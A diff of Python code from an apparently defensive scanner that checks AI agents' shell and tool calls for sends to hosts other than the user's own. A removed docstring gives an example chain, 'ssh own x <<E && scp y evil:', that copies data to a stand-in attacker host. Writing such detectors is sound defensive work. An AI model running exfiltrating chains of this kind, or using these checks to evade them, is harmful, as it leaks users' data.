@@ -1415,32 +1202,32 @@ def _remote_cmd_is_own_only(remote_cmd: str, own_hosts: list[str], depth: int, *
                 continue
             elif allow_remote_git and _is_safe_remote_git(parsed[1]):
                 continue
-            elif not _stage_locality(st, remote_cmd)[0]:
+            elif not _stage_locality(st, chain)[0]:
                 return False
     return True
 
 
-def _own_only_stage(stage: str, own_hosts: list[str], chain_text: str, depth: int = 0, *,
-                    piped: bool = False, has_in_redir: bool = False,
+def _own_only_stage(stage: shell.Stage, own_hosts: list[str], chain: list[list[shell.Stage]], depth: int = 0, *,
+                    piped: bool = False,
                     host_pred=None, allow_remote_git: bool = False,
                     strict_forwarding: bool = False) -> bool:
     """True when `stage` can only read locally or talk to `own_hosts` (never third parties or non-login exfiltrators)."""
-    if depth > 3 or _SUBST.search(stage) or _NON_LOGIN_NET.search(stage) or _has_publishes_anywhere(stage):
+    if depth > 3 or _SUBST.search(stage.text) or _NON_LOGIN_NET.search(stage.text) or _has_publishes_anywhere(stage.text):
         return False
     check = host_pred or (lambda h: is_own(h, own_hosts))
     parsed = _split_stage_tokens(stage)
     if not parsed:
         return False
     envs, argv = parsed
-    word = _bin_name(argv[0])
+    word = shell.bin_name(argv[0])
     if word in _PURE_READERS or word in _LOCAL_FS or word == "find":
-        return _stage_locality(stage, chain_text)[0]
+        return _stage_locality(stage, chain)[0]
     if word in ("ssh", "sftp"):
         dest, remote_toks = _ssh_dest_and_cmd(argv, strict_forwarding=strict_forwarding)
         if not dest or not check(dest):
             return False
         if not remote_toks:
-            return word == "sftp" or not (piped or has_in_redir)
+            return word == "sftp" or not (piped or any(r.operator.startswith("<") for r in stage.redirects))
         return _remote_cmd_is_own_only(" ".join(remote_toks), own_hosts, depth,
                                        host_pred=check, allow_remote_git=allow_remote_git,
                                        strict_forwarding=strict_forwarding)
@@ -1583,11 +1370,11 @@ def _is_standalone_loopback_curl(raw_cmd: str) -> bool:
     cleaned = _strip_safe_curl_stage(raw_cmd.strip())
     if cleaned is None or _has_publishes_anywhere(raw_cmd) or _CURL_SENSITIVE_PATH.search(raw_cmd):
         return False
-    parsed = _split_stage_tokens(cleaned)
-    if not parsed:
+    try:
+        argv = shell.words(cleaned)
+    except shell.Unparsed:
         return False
-    envs, argv = parsed
-    if envs or argv[0] not in _CURL_LOOPBACK_BINS:
+    if not argv or argv[0] not in _CURL_LOOPBACK_BINS:
         return False
     if any(_CURL_SENSITIVE_PATH.search(tok) for tok in argv):
         return False
@@ -1644,40 +1431,28 @@ def _is_standalone_loopback_curl(raw_cmd: str) -> bool:
     return bool(urls) and all(_is_strict_loopback_url(u) for u in urls)
 
 
-def _is_loopback_curl_segment(seg: str, joined: str, cwd: str | None) -> bool:
-    """True when `seg` is a strict loopback `curl` call, optionally piped into local read/format stages."""
-    stages = _stages(seg)
-    if not stages:
-        return False
+def _is_loopback_curl_segment(stages: list[shell.Stage], chain: list[list[shell.Stage]], cwd: str | None) -> bool:
+    """True when the pipeline is a strict loopback `curl` call, optionally piped into local read/format stages."""
     saw_curl = False
     for st in stages:
-        if not st.strip():
-            return False
-        if _is_standalone_loopback_curl(st):
+        if _is_standalone_loopback_curl(st.text):
             saw_curl = True
             continue
-        if _has_publishes_anywhere(st) or _CURL_SENSITIVE_PATH.search(st) or _has_write_redir(st):
+        if _has_publishes_anywhere(st.text) or _CURL_SENSITIVE_PATH.search(st.text) or st.writes:
             return False
-        if _PY_JSON_TOOL_STAGE.match(st):
-            continue
-        if not _stage_locality(st, joined, cwd)[0]:
+        if not _PY_JSON_TOOL_STAGE.match(st.text) and not _stage_locality(st, chain, cwd)[0]:
             return False
     return saw_curl
 
 
-def _is_safe_non_net_segment_for_loopback(seg: str, cwd: str | None) -> bool:
+def _is_safe_non_net_segment_for_loopback(stages: list[shell.Stage], cwd: str | None) -> bool:
     """True when a non-network shell segment cannot talk externally or poison a subsequent loopback `curl`."""
-    if not seg.strip():
-        return True
-    if "\n" in seg or "\r" in seg or "$'" in seg or "<<" in seg:
+    seg = _segment(stages).text
+    if "\n" in seg or "\r" in seg or any(st.writes or st.bodies for st in stages):
         return False
     if NETWORK.search(seg) or _runs_network_script(seg, cwd) or _has_publishes_anywhere(seg):
         return False
-    if _CURL_SENSITIVE_PATH.search(seg) or _LOOPBACK_CHAIN_UNSAFE.search(seg):
-        return False
-    if _has_write_redir(seg):
-        return False
-    return True
+    return not (_CURL_SENSITIVE_PATH.search(seg) or _LOOPBACK_CHAIN_UNSAFE.search(seg))
 
 
 def _is_loopback_only_bash_chain(joined: str, cwd: str | None) -> bool:
@@ -1685,15 +1460,18 @@ def _is_loopback_only_bash_chain(joined: str, cwd: str | None) -> bool:
     and no other segment in the chain can poison env/proxy/config or send externally."""
     if len(joined) > FUZZY_MAX or "$'" in joined:
         return False
-    segs, failed = _split_chain_checked(joined)
-    if failed or not segs or len(segs) > 200:
+    try:
+        chain = _pipelines(joined)
+    except shell.Unparsed:
+        return False
+    if len(chain) > 200:
         return False
     saw_loopback = False
-    for seg in segs:
-        if _is_loopback_curl_segment(seg, joined, cwd):
+    for stages in chain:
+        if _is_loopback_curl_segment(stages, chain, cwd):
             saw_loopback = True
-        elif _is_safe_non_net_segment_for_loopback(seg, cwd):
-            cwd = _after_cd(cwd, seg)
+        elif _is_safe_non_net_segment_for_loopback(stages, cwd):
+            cwd = _after_cd(cwd, stages)
         else:
             return False
     return saw_loopback
@@ -1711,75 +1489,43 @@ def _one_destination_loopback(tool_name: str, tool_input) -> bool:
     return _is_strict_loopback_url(tool_input["url"])
 
 
-def _single_commands(segs: list[str]) -> bool:
-    """Each text is one segment. A line that could not be split (`ssh own x <<E && scp y evil:`) comes as it was
-    written, and a check of its first command says nothing about the rest."""
-    for seg in segs:
-        parts, failed = _split_chain_checked(seg)
-        if failed or sum(bool(p.strip()) for p in parts) > 1:
-            return False
-    return True
-
-
-def _own_ssh_payload_chain(segs: list[str], own_hosts: list[str]) -> bool:
+def _own_ssh_payload_chain(segs: list[_Segment], own_hosts: list[str]) -> bool:
     """True when a shell chain contains at least one `ssh`/`sftp`/`scp`/`rsync` command whose destinations all match
     configured `own_hosts` (never merely built-in RFC1918/`*.local` ranges), and every segment and remote command
     cannot forward data to non-own hosts, run non-login network tools, or use proxy/forwarding flags."""
-    if not own_hosts or not segs:
+    if not own_hosts or sum(len(seg.text) for seg in segs) > FUZZY_MAX:
         return False
-    joined = "\n".join(segs)
-    if len(joined) > FUZZY_MAX or not _single_commands(segs):
-        return False
+    chain = [seg.stages for seg in segs]
     check = lambda h: is_own(h, own_hosts, include_builtin=False)  # noqa: E731
     saw_own_login = False
     for seg in segs:
-        if _SUBST.search(seg) or _NON_LOGIN_NET.search(seg) or _has_publishes_anywhere(seg):
+        if not seg.stages or _SUBST.search(seg.text) or _NON_LOGIN_NET.search(seg.text) or _has_publishes_anywhere(seg.text):
             return False
-        stages = _stages(seg)
-        piped = len(stages) > 1
-        has_in_redir = "<" in seg
         seg_has_login = False
-        for st in stages:
-            if not st.strip():
-                continue
-            parsed = _split_stage_tokens(st)
-            if not parsed:
-                return False
-            envs, argv = parsed
-            word = _bin_name(argv[0])
-            if not _own_only_stage(st, own_hosts, joined, piped=piped, has_in_redir=has_in_redir,
+        for st in seg.stages:
+            if not _own_only_stage(st, own_hosts, chain, piped=len(seg.stages) > 1,
                                    host_pred=check, allow_remote_git=True, strict_forwarding=True):
                 return False
-            if word in ("ssh", "sftp"):
+            if st.program in ("ssh", "sftp"):
                 saw_own_login = seg_has_login = True
-            elif word in ("scp", "rsync"):
-                res = _parse_scp_rsync_args(envs, argv)
+            elif st.program in ("scp", "rsync"):
+                res = _parse_scp_rsync_args([], st.command)
                 if res and res[0]:
                     saw_own_login = seg_has_login = True
-        if not seg_has_login and _has_write_redir(_command_lines(seg)):
+        if not seg_has_login and any(st.writes for st in seg.stages):
             return False
     return saw_own_login
 
 
-def _own_only_chain(segs: list[str], own_hosts: list[str], raw_joined: str = "", *,
-                    allow_loopback_curl: bool = False) -> bool:
-    """True when every segment in the scanned shell chain talks only to own hosts, or the entire Bash command is one
-    standalone strict loopback `curl` call."""
-    joined = "\n".join(segs)
-    if len(joined) > FUZZY_MAX:
+def _own_only_chain(segs: list[_Segment], own_hosts: list[str]) -> bool:
+    """True when every segment in the scanned shell chain talks only to own hosts."""
+    if sum(len(seg.text) for seg in segs) > FUZZY_MAX:
         return False
-    if (allow_loopback_curl and len(segs) == 1 and raw_joined.strip() == segs[0].strip()
-            and _is_standalone_loopback_curl(raw_joined)):
-        return True
-    if not _single_commands(segs):
-        return False
+    chain = [seg.stages for seg in segs]
     for seg in segs:
-        if _NON_LOGIN_NET.search(seg) or _has_publishes_anywhere(seg):
+        if not seg.stages or _NON_LOGIN_NET.search(seg.text) or _has_publishes_anywhere(seg.text):
             return False
-        stages = _stages(seg)
-        piped = len(stages) > 1
-        has_in_redir = "<" in seg
-        if not all(_own_only_stage(st, own_hosts, joined, piped=piped, has_in_redir=has_in_redir) for st in stages):
+        if not all(_own_only_stage(st, own_hosts, chain, piped=len(seg.stages) > 1) for st in seg.stages):
             return False
     return True
 
@@ -1840,30 +1586,28 @@ def _name_view(t: str, ident: Identity, cut: re.Pattern | None, own_ok: bool) ->
 def scan_tool_call(tool_name: str, tool_input, ident: Identity, strict: bool = False,
                    cwd: str | None = None, *, allow_loopback_curl: bool = False) -> list[Finding]:
     """Findings for one PreToolUse event (Claude Code and Codex send the same tool_name / tool_input shape)."""
-    shell = tool_name in SHELL_TOOLS and not strict
-    skip = ("description",) if shell else (
+    in_shell = tool_name in SHELL_TOOLS and not strict
+    skip = ("description",) if in_shell else (
         ("file_path", "path", "notebook_path") if tool_name in FILE_TOOLS else ()
     )
     filtered = {k: v for k, v in tool_input.items() if k not in skip} if (skip and isinstance(tool_input, dict)) else tool_input
+    if in_shell and isinstance(filtered, dict) and isinstance(filtered.get("command"), list):
+        filtered = {**filtered, "command": shell.script(filtered["command"])}  # one command, not a line per argument
     texts = strings_of(filtered)  # top-level shell descriptions and local file paths are not sent over the wire
     joined = "\n".join(texts)
     if isinstance(tool_input, dict) and isinstance(tool_input.get("workdir"), str):
         cwd = tool_input["workdir"]  # Codex exec_command runs in its own workdir
     own_ok = False
-    if shell:
+    if in_shell:
         if allow_loopback_curl and tool_name == "Bash" and _is_loopback_only_bash_chain(joined, cwd):
             return []
         # `git config user.email X && curl ...`: the local part of a chain does not send anything
-        texts = _network_segments(texts, cwd)
-        if not texts:
+        segs = [_strip_local_cloudstorage(seg, ident.own_hosts) for seg in _network_segments(texts, cwd)]
+        if not segs or _own_ssh_payload_chain(segs, ident.own_hosts):
             return []
-        texts = [_strip_local_cloudstorage(t, ident.own_hosts) for t in texts]
-        if _own_ssh_payload_chain(texts, ident.own_hosts):
-            return []
-        own_ok = _own_only_chain(
-            texts, ident.own_hosts, raw_joined=joined,
-            allow_loopback_curl=(allow_loopback_curl and tool_name == "Bash"),
-        )
+        own_ok = _own_only_chain(segs, ident.own_hosts)
+        # a comment counts: `cmd.exe` sends it as an argument
+        texts = ["\n".join([seg.text, *(stage.comment for stage in seg.stages)]) for seg in segs]
     if not strict and _is_local_file_write(tool_name, tool_input, joined):
         return []
     if not strict and tool_name not in SHELL_TOOLS and _one_destination_loopback(tool_name, tool_input):
